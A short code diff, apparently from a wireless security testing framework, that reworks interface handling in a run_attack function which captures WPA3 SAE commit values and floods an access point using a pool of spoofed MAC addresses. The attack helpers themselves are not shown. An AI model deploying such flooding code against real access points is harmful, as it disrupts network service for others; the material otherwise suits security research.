@@ -66,10 +66,11 @@ void run_attack(RunStatus &rs) {
 	const string ssid = ap_ssid.empty() ? hostapd::get_ssid(rs, "client") : ap_ssid;
 	const HWAddress<6> ap_mac = ap.get(SK::mac);
 
+	const ActorPtr gc = rs.get_actor("get_commit");
 	auto sae_per_group = random_dh
-		? cookie_guzzler::get_commit_values_all_groups(rs, attacker.get_mon_iface(), ap_mac)
+		? cookie_guzzler::get_commit_values_all_groups(rs, attacker.get(SK::iface), ap_mac)
 		: [&]() -> unordered_map<uint16_t, sae_helper::SAEPair> {
-			auto s = cookie_guzzler::get_commit_values(rs, attacker.get(SK::iface), attacker.get_mon_iface(), ssid, ap_mac, 30); //TODO hardcoded sae group
+			auto s = cookie_guzzler::get_commit_values(rs, gc.get(SK::iface), attacker.get(SK::iface), ssid, ap_mac, 30); //TODO hardcoded sae group
 			if(!s) throw run_err("Failed to capture SAE commit values");
 			return {{s->group_id, std::move(*s)}};
 		}();
@@ -88,7 +89,7 @@ void run_attack(RunStatus &rs) {
 
 	const vector<HWAddress<6>> mac_pool = build_mac_pool(rs, pool_size, use_conn_stas);
 
-	auto [fd, sock_addr] = bl0ck_attack::get_unblocking_socket(attacker.get_mon_iface());
+	auto [fd, sock_addr] = bl0ck_attack::get_unblocking_socket(attacker.get(SK::iface));
 
 	rs.start_observers();
 	log(LogLevel::INFO, "Attack started with {} group(s), pool_size={}", available_groups.size(), pool_size);
